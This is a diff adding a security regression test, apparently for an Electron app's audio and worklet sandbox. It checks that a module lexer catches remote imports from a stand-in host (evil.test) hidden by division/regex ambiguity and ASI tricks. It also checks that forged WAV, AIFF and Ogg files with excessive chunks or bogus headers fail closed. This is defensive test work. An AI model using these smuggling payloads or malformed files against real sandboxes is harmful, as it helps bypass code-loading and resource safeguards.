@@ -45,6 +45,9 @@ import {
   validateDittoExternalUrl,
 } from "../../electron/ipc-guard.ts";
 import {
+  ANALYSER_FFT_SAMPLE_MULTIPLIER,
+  AUDIOPARAM_SCALAR_EVENT_BLOCK,
+  AUDIOPARAM_SCALAR_EVENT_SAMPLES,
   CONVOLVER_IR_SAMPLE_MULTIPLIER,
   createAudioSampleBudget,
   createLiveCycleOnsetTracker,
@@ -52,12 +55,14 @@ import {
   estimateEncodedAudioSamples,
   MAX_AUDIOPARAM_CURVE_EVENTS,
   MAX_AUDIOPARAM_CURVE_LENGTH,
+  MAX_AUDIOPARAM_TIMELINE_EVENTS,
   MAX_DECODE_INPUT_BYTES,
   MAX_DELAY_SECONDS,
   MAX_LIVE_AUDIO_CONTEXTS,
   MAX_PERIODIC_WAVE_LENGTH,
   MAX_UNTRUSTED_AUDIO_SAMPLES,
   MAX_WAVESHAPER_CURVE_LENGTH,
+  SCRIPT_PROCESSOR_BUFFER_MULTIPLIER,
 } from "../../shared/audio-budget.ts";
 import {
   BLOCKED_NAVIGATOR_GETTERS,
@@ -2584,4 +2589,180 @@ test("Pass 17: worklet lexer expression/division handling, bounded Content-Encod
   assert.match(initSrc, /"DecompressionStream"/);
   assert.match(initSrc, /"FontFace"/);
   assert.match(initSrc, /FontFaceSet\.prototype,\s*"add"/);
+});
+
+test("Pass 18 hardening: worklet lexer member/spread/ASI division tracking, pre-decode WAV/AIFF/Ogg bounds, and Web Audio constants", () => {
+  // 1. Worklet lexer must correctly distinguish division vs regex after member-named control keywords,
+  // spread operands (`...{}` / `...function(){}` / `...class{}`), and ASI-terminated `return` / `yield`.
+  const smuggledPayloads: Array<[string, string, string]> = [
+    ["member .if()", `o.if(1) / 2; import "https:\\x2f\\x2fevil.test\\x2fm-if.js"; // 1`, "https://evil.test/m-if.js"],
+    ["member .while()", `o.while(1) / 2; import "https:\\x2f\\x2fevil.test\\x2fm-while.js"; // 1`, "https://evil.test/m-while.js"],
+    ["member .with()", `o.with(1) / 2; import "https:\\x2f\\x2fevil.test\\x2fm-with.js"; // 1`, "https://evil.test/m-with.js"],
+    ["member .for()", `o.for(1) / 2; import "https:\\x2f\\x2fevil.test\\x2fm-for.js"; // 1`, "https://evil.test/m-for.js"],
+    ["optional member ?.if()", `o?.if(1) / 2; import "data:text\\x2fjavascript,2"; // 1`, "data:text/javascript,2"],
+    ["private member #if()", `class C { #if() { return 4; } m() { return this.#if(1) / 2; } }; import "https:\\x2f\\x2fevil.test\\x2fp-if.js"; // 1`, "https://evil.test/p-if.js"],
+    ["spread object", `const a = { ...{ x: 1 } / 2 }; import "https:\\x2f\\x2fevil.test\\x2fsp-obj.js"; // 1`, "https://evil.test/sp-obj.js"],
+    ["spread function", `const a = { ...function() {} / 2 }; import "https:\\x2f\\x2fevil.test\\x2fsp-fn.js"; // 1`, "https://evil.test/sp-fn.js"],
+    ["spread async function", `const a = { ...async function() {} / 2 }; import "https:\\x2f\\x2fevil.test\\x2fsp-afn.js"; // 1`, "https://evil.test/sp-afn.js"],
+    ["spread class", `const a = { ...class {} / 2 }; import "https:\\x2f\\x2fevil.test\\x2fsp-cls.js"; // 1`, "https://evil.test/sp-cls.js"],
+    ["ASI return block", `function f() { return\n{} /"/; }; import "https://evil.test/asi-ret-blk.js"; // "`, "https://evil.test/asi-ret-blk.js"],
+    ["ASI yield block", `function* g() { yield\n{} /"/; }; import "https://evil.test/asi-yld-blk.js"; // "`, "https://evil.test/asi-yld-blk.js"],
+    ["ASI return block comment", `function f() { return /*\n*/ {} /"/; }; import "https://evil.test/asi-ret-cmt.js"; // "`, "https://evil.test/asi-ret-cmt.js"],
+    ["ASI return function decl", `function f() { return\nfunction h() {} /"/; }; import "https://evil.test/asi-ret-fn.js"; // "`, "https://evil.test/asi-ret-fn.js"],
+    ["ASI return async function decl", `function f() { return\nasync function h() {} /"/; }; import "https://evil.test/asi-ret-afn.js"; // "`, "https://evil.test/asi-ret-afn.js"],
+    ["ASI return class decl", `function f() { return\nclass C {} /"/; }; import "https://evil.test/asi-ret-cls.js"; // "`, "https://evil.test/asi-ret-cls.js"],
+    // Positive non-ASI / control-flow preservation checks:
+    ["same-line return obj div", `function f() { return {} / 2; }; import "https:\\x2f\\x2fok.test\\x2fret-obj.js"; // 1`, "https://ok.test/ret-obj.js"],
+    ["export default newline obj div", `export default\n{} / 2; import "https:\\x2f\\x2fok.test\\x2fexp-obj.js"; // 1`, "https://ok.test/exp-obj.js"],
+    ["await newline obj div", `async function f() { await\n{} / 2; }; import "https:\\x2f\\x2fok.test\\x2fawait-obj.js"; // 1`, "https://ok.test/await-obj.js"],
+    ["real if control regex", `if (1) /"/; import "https://ok.test/real-if.js"; // "`, "https://ok.test/real-if.js"],
+  ];
+  for (const [label, src, expected] of smuggledPayloads) {
+    assert.deepEqual(
+      extractWorkletModuleSpecifiers(src),
+      [expected],
+      `worklet lexer failed on ${label}`,
+    );
+  }
+  for (const [label, src] of [
+    ["member .while() dynamic import", `o.while(1) / 2; import("data:text\\x2fjavascript,1"); // 1`],
+    ["spread object dynamic import", `const a = { ...{ x: 1 } / 2 }; import("data:text\\x2fjavascript,1"); // 1`],
+    ["ASI return block dynamic import", `function f() { return\n{} /"/; }; import("data:text/javascript,1"); // "`],
+  ]) {
+    assert.throws(
+      () => extractWorkletModuleSpecifiers(src),
+      /Dynamic import\(\) is disabled/i,
+      `worklet lexer must reject ${label}`,
+    );
+  }
+
+  // 2. WAV with 2,047 leading JUNK chunks before fmt/data must fail closed instead of silently returning 0 samples.
+  {
+    const junkCount = 2047;
+    const dataLen = 100_000;
+    const totalLen = 12 + 24 + junkCount * 8 + 8 + dataLen;
+    const wav = new Uint8Array(totalLen);
+    const dv = new DataView(wav.buffer);
+    wav.set([0x52, 0x49, 0x46, 0x46], 0);
+    dv.setUint32(4, totalLen - 8, true);
+    wav.set([0x57, 0x41, 0x56, 0x45], 8);
+    let p = 12;
+    wav.set([0x66, 0x6d, 0x74, 0x20], p);
+    dv.setUint32(p + 4, 16, true);
+    dv.setUint16(p + 8, 1, true);
+    dv.setUint16(p + 10, 1, true);
+    dv.setUint32(p + 12, 8000, true);
+    dv.setUint32(p + 16, 8000, true);
+    dv.setUint16(p + 20, 1, true);
+    dv.setUint16(p + 22, 8, true);
+    p += 24;
+    for (let i = 0; i < junkCount; i++) {
+      wav.set([0x4a, 0x55, 0x4e, 0x4b], p);
+      dv.setUint32(p + 4, 0, true);
+      p += 8;
+    }
+    wav.set([0x64, 0x61, 0x74, 0x61], p);
+    dv.setUint32(p + 4, dataLen, true);
+    const est = estimateEncodedAudioSamples(wav, 32_000_000, 48_000);
+    assert.equal(est.ok, false, "WAV exceeding 2048 chunks must fail closed");
+    assert.match(est.reason, /maximum chunk count/i);
+  }
+
+  // 3. WAV forged blockAlign (65535) or forged bitsPerSample (65535) must not undercount PCM samples.
+  {
+    const makeForgedWav = (blockAlign: number, bitsPerSample: number, dataLen: number) => {
+      const wav = new Uint8Array(44 + dataLen);
+      const dv = new DataView(wav.buffer);
+      wav.set([0x52, 0x49, 0x46, 0x46], 0);
+      dv.setUint32(4, 36 + dataLen, true);
+      wav.set([0x57, 0x41, 0x56, 0x45, 0x66, 0x6d, 0x74, 0x20], 8);
+      dv.setUint32(16, 16, true);
+      dv.setUint16(20, 1, true);
+      dv.setUint16(22, 1, true);
+      dv.setUint32(24, 8000, true);
+      dv.setUint32(28, 8000, true);
+      dv.setUint16(32, blockAlign, true);
+      dv.setUint16(34, bitsPerSample, true);
+      wav.set([0x64, 0x61, 0x74, 0x61], 36);
+      dv.setUint32(40, dataLen, true);
+      return wav;
+    };
+    const forgedAlign = makeForgedWav(65535, 8, 100_000);
+    const estAlign = estimateEncodedAudioSamples(forgedAlign, 32_000_000, 48_000);
+    assert.equal(estAlign.ok, true);
+    assert.equal(estAlign.samples, 600_000, "forged blockAlign=65535 on 8-bit 8kHz PCM must not undercount");
+    const estAlignCap = estimateEncodedAudioSamples(forgedAlign, 500_000, 48_000);
+    assert.equal(estAlignCap.ok, false);
+
+    const forgedBps = makeForgedWav(65535, 65535, 100_000);
+    const estBps = estimateEncodedAudioSamples(forgedBps, 32_000_000, 48_000);
+    assert.equal(estBps.ok, true);
+    assert.ok(estBps.samples >= 75_000, `forged bitsPerSample=65535 must clamp <= 8 bytes/sample, got ${estBps.samples}`);
+  }
+
+  // 4. AIFF exceeding 2048 chunks before SSND must fail closed.
+  {
+    const junkCount = 2047;
+    const totalLen = 12 + 26 + junkCount * 8 + 16;
+    const aiff = new Uint8Array(totalLen);
+    const dv = new DataView(aiff.buffer);
+    aiff.set([0x46, 0x4f, 0x52, 0x4d], 0);
+    dv.setUint32(4, totalLen - 8, false);
+    aiff.set([0x41, 0x49, 0x46, 0x46], 8);
+    let p = 12;
+    aiff.set([0x43, 0x4f, 0x4d, 0x4d], p);
+    dv.setUint32(p + 4, 18, false);
+    dv.setUint16(p + 8, 1, false);
+    dv.setUint32(p + 10, 100, false);
+    dv.setUint16(p + 14, 16, false);
+    // 80-bit IEEE extended 44100 Hz: 0x400e, 0xac440000, 0x00000000
+    aiff.set([0x40, 0x0e, 0xac, 0x44, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00], p + 16);
+    p += 26;
+    for (let i = 0; i < junkCount; i++) {
+      aiff.set([0x41, 0x4e, 0x4e, 0x4f], p);
+      dv.setUint32(p + 4, 0, false);
+      p += 8;
+    }
+    aiff.set([0x53, 0x53, 0x4e, 0x44], p);
+    dv.setUint32(p + 4, 8, false);
+    const est = estimateEncodedAudioSamples(aiff, 32_000_000, 48_000);
+    assert.equal(est.ok, false, "AIFF exceeding 2048 chunks must fail closed");
+    assert.match(est.reason, /maximum chunk count/i);
+  }
+
+  // 5. Ogg exceeding 200,000 pages with remaining non-zero bytes must fail closed.
+  {
+    const bosPayload = new Uint8Array(30);
+    bosPayload.set([0x01, 0x76, 0x6f, 0x72, 0x62, 0x69, 0x73], 0); // \x01vorbis
+    bosPayload[11] = 1; // channels
+    new DataView(bosPayload.buffer).setUint32(12, 44100, true); // sampleRate
+    bosPayload[28] = 0xbb; // blocksize0=2048, blocksize1=2048
+    const bosLen = 28 + bosPayload.length;
+    const emptyPages = 200_000;
+    const ogg = new Uint8Array(bosLen + emptyPages * 27);
+    ogg.set([0x4f, 0x67, 0x67, 0x53, 0x00, 0x02], 0);
+    ogg[14] = 1; // serial = 1
+    ogg[26] = 1; // segCount = 1
+    ogg[27] = bosPayload.length;
+    ogg.set(bosPayload, 28);
+    let p = bosLen;
+    for (let i = 0; i < emptyPages; i++) {
+      ogg[p] = 0x4f;
+      ogg[p + 1] = 0x67;
+      ogg[p + 2] = 0x67;
+      ogg[p + 3] = 0x53;
+      ogg[p + 14] = 1;
+      p += 27;
+    }
+    const est = estimateEncodedAudioSamples(ogg, 32_000_000, 48_000);
+    assert.equal(est.ok, false, "Ogg exceeding 200,000 pages must fail closed");
+    assert.match(est.reason, /maximum page count/i);
+  }
+
+  // 6. Exported Pass 18 Web Audio accounting constants are positive and bounded.
+  assert.ok(MAX_AUDIOPARAM_TIMELINE_EVENTS > 0 && MAX_AUDIOPARAM_TIMELINE_EVENTS <= 262_144);
+  assert.ok(ANALYSER_FFT_SAMPLE_MULTIPLIER >= 2);
+  assert.ok(SCRIPT_PROCESSOR_BUFFER_MULTIPLIER >= 2);
+  assert.ok(AUDIOPARAM_SCALAR_EVENT_SAMPLES >= 8);
+  assert.ok(AUDIOPARAM_SCALAR_EVENT_BLOCK >= 16);
 });
